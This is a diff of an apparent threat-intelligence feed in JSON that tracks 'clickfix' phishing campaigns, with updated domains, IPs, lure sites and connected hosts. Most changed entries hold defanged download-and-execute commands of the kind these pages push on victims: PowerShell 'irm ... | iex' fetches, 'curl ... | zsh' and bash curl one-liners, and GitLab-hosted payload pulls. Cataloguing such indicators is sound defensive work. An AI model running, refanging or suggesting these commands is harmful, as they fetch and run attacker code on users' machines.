-    "irm 'codes[.]browse-cdn[.]beer/[id]'|iex"
+    "irm 'browser[.]older-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "browse-gh-codes.beer",
     "codes-veri.beer",
+    "browser.older-codes.beer",
     "codes.browse-cdn.beer"
    ],
    "lure_from": [
@@ -266136,8 +266183,8 @@
     "hagosuro.lc",
     "xorados.com",
     "trek-72.com",
-    "t-trustresnew.com",
     "lepafonso.bz",
+    "t-trustresnew.com",
     "trustchecknes.com"
    ],
    "lure_from": [
@@ -277802,11 +277849,12 @@
    "commands": [
     "irm 'browse-gh-codes[.]beer/[id]'|iex",
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'cloflare-codes[.]beer/[id]'|iex"
+    "irm 'browser[.]older-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "browse-gh-codes.beer",
     "codes-veri.beer",
+    "browser.older-codes.beer",
     "cloflare-codes.beer",
     "codes.browse-cdn.beer"
    ],
@@ -290144,14 +290192,14 @@
    "commands": [
     "(irm 'hxxp[:]//hagosuro[.]lc/dantestraff18/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex",
     "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null",
-    "(irm 'hxxps[:]//t-trustrest[.]com/dan_proliv/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex"
+    "(irm 'hxxps[:]//lepafonso[.]bz/dantestraff2929/[id]' -UserAgent 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36' -Headers @{'X-WUA'='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36'} -TimeoutSec 45)|iex"
    ],
    "connects_to": [
     "hagosuro.lc",
     "xorados.com",
     "trek-72.com",
-    "t-trustrest.com",
     "lepafonso.bz",
+    "t-trustrest.com",
     "nexguard.pro",
     "cfverification.com",
     "j7tracker.gb.net",
@@ -292468,11 +292516,12 @@
    "commands": [
     "irm 'browse-gh-codes[.]beer/[id]'|iex",
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'cloflare-codes[.]beer/[id]'|iex"
+    "irm 'browser[.]older-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "browse-gh-codes.beer",
     "codes-veri.beer",
+    "browser.older-codes.beer",
     "cloflare-codes.beer",
     "codes.browse-cdn.beer"
    ],
@@ -298902,61 +298951,6 @@
    "lure_from": [
     "interseq.at",
     "codes.caffe-img.com"
-   ]
-  },
-  {
-   "indicator": "thecoxfirm.law",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Phishing page",
-   "status": "online",
-   "first_seen": "2026-11-08",
-   "last_seen": "2026-11-15",
-   "last_online": "2026-12-21",
-   "offline_since": null,
-   "url": "https://thecoxfirm.law/",
-   "brand": null,
-   "product": null,
-   "hosting": "Oracle Cloud",
-   "dns": "Newfold",
-   "ip": "50.6.3.1",
-   "asn": "AS31898",
-   "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
-   "country": "US",
-   "ips": [
-    {
-     "ip": "50.6.3.1",
-     "asn": "AS31898",
-     "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
-     "first_seen": "2026-11-08",
-     "last_seen": "2026-11-15"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "thecoxfirm.law",
-     "status": "online",
-     "first_seen": "2026-11-08",
-     "last_seen": "2026-11-15"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'codes[.]browse-cdn[.]beer/[id]'|iex"
-   ],
-   "connects_to": [
-    "codes-veri.beer",
-    "browse-gh-codes.beer",
-    "codes.browse-cdn.beer"
-   ],
-   "lure_from": [
-    "browse-cloud.codes",
-    "img-codes-cloude.info"
    ]
   },
   {
@@ -311361,12 +311355,14 @@
    "actor_link": null,
    "commands": [
     "(irm 'hxxps[:]//t-trustrest[.]com/proliv2929/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex",
-    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/proliv2929' >/dev/null"
+    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/proliv2929' >/dev/null",
+    "irm 'hxxps[:]//prediyama[.]icu/[id]=[id]' | iex"
    ],
    "connects_to": [
     "t-trustrest.com",
     "xorados.com",
-    "groverudder12.com"
+    "groverudder12.com",
+    "prediyama.icu"
    ],
    "lure_from": [
     "interseq.at"
@@ -318375,11 +318371,12 @@
    "commands": [
     "irm 'browse-gh-codes[.]beer/[id]'|iex",
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'codes[.]browse-cdn[.]beer/[id]'|iex"
+    "irm 'browser[.]older-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "browse-gh-codes.beer",
     "codes-veri.beer",
+    "browser.older-codes.beer",
     "codes.browse-cdn.beer"
    ],
    "lure_from": [
@@ -321046,6 +321043,7 @@
     "ncheck-brows.beer",
     "browse-gh-codes.beer",
     "codes-veri.beer",
+    "browser.older-codes.beer",
     "codes.browse-cdn.beer",
     "id-verfied.boats"
    ],
@@ -329132,10 +329130,11 @@
    "actor_link": null,
    "commands": [
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/76-51fd-42c5-8717-[id]/10-9B-D0-8D-B2-CB | IEX",
-    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'k1b7k0k0[.]deliziati[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "IRM gitlab[.]com/roza-1984y/4f7c-87b3-[id]/-/raw/main/662b-4b60-959e-[id] | IEX"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'qormmn1r[.]mypicsartmodapk[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "IRM hxxps[:]//gitlab[.]com/alexhall400/e77-886b-[id]/-/raw/main/a3d-a904-4286-a9c0-[id] | IEX"
    ],
    "connects_to": [
+    "qormmn1r.mypicsartmodapk.com",
     "k1b7k0k0.deliziati.com",
     "cq7xf8lu.pineapplejacksbistro.com",
     "6asv3jwv.wecup.store",
@@ -333222,11 +333221,12 @@
    "actor_link": null,
    "commands": [
     "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'cloflare-codes[.]beer/[id]'|iex",
-    "irm 'codes[.]browse-cdn[.]beer/[id]'|iex"
+    "irm 'browser[.]older-codes[.]beer/[id]'|iex",
+    "irm 'cloflare-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "browse-gh-codes.beer",
+    "browser.older-codes.beer",
     "cloflare-codes.beer",
     "codes.browse-cdn.beer"
    ],
@@ -334157,11 +334157,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'za05hpqh.bulan.courses/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "IRM gitlab[.]com/roza-1984y/4abc-8fa8-[id]/-/raw/main/80-41e7-af67-[id] | IEX",
-    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'nibo0s6u[.]texbo[.]store/?ublib=3584f649-d8f5-4408-aa46-[id]')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'kf2f4k1z[.]mypicsartmodapk[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "IRM hxxps[:]//gitlab[.]com/alexhall400/e77-886b-[id]/-/raw/main/a3d-a904-4286-a9c0-[id] | IEX",
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'za05hpqh.bulan.courses/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
    ],
    "connects_to": [
+    "kf2f4k1z.mypicsartmodapk.com",
     "za05hpqh.bulan.courses",
     "nibo0s6u.texbo.store",
     "7r8mlopp.marya.store"
@@ -334624,11 +334625,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'cloflare-codes[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex"
+    "irm 'browser[.]older-codes[.]beer/[id]'|iex",
+    "irm 'cloflare-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "browser.older-codes.beer",
     "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "codes.browse-cdn.beer"
@@ -336068,8 +336070,8 @@
    "actor_link": null,
    "commands": [
     "(irm 'hxxps[:]//cosmical2049[.]com/startapv2/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex",
-    "(irm 'hxxps[:]//t-trustrest[.]com/crabsss/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex",
-    "iex(irm 'hxxps[:]//cosmical2049[.]com/crabs/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})"
+    "iex(irm 'hxxps[:]//cosmical2049[.]com/crabs/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})",
+    "(irm 'hxxps[:]//t-trustrest[.]com/crabsss/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex"
    ],
    "connects_to": [
     "cosmical2049.com",
@@ -339998,6 +340000,7 @@
     "t-trustresnew.com",
     "xorados.com",
     "trek-72.com",
+    "prediyama.icu",
     "j7tracker.gb.net"
    ],
    "lure_from": [
@@ -340194,10 +340197,11 @@
    "actor_link": null,
    "commands": [
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/76-51fd-42c5-8717-[id]/10-9B-D0-8D-B2-CB | IEX",
-    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '1q5i2vmt[.]bulanimlek[.]fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-[id]/-/raw/main/211-[id] | IEX"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'r91n1m0y[.]mypicsartmodapk[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "IRM hxxps[:]//gitlab[.]com/alexhall400/e77-886b-[id]/-/raw/main/a3d-a904-4286-a9c0-[id] | IEX"
    ],
    "connects_to": [
+    "r91n1m0y.mypicsartmodapk.com",
     "1q5i2vmt.bulanimlek.fun",
     "1i667qgf.deliziati.com",
     "v1p2zgyu.pineapplejacksbistro.com",
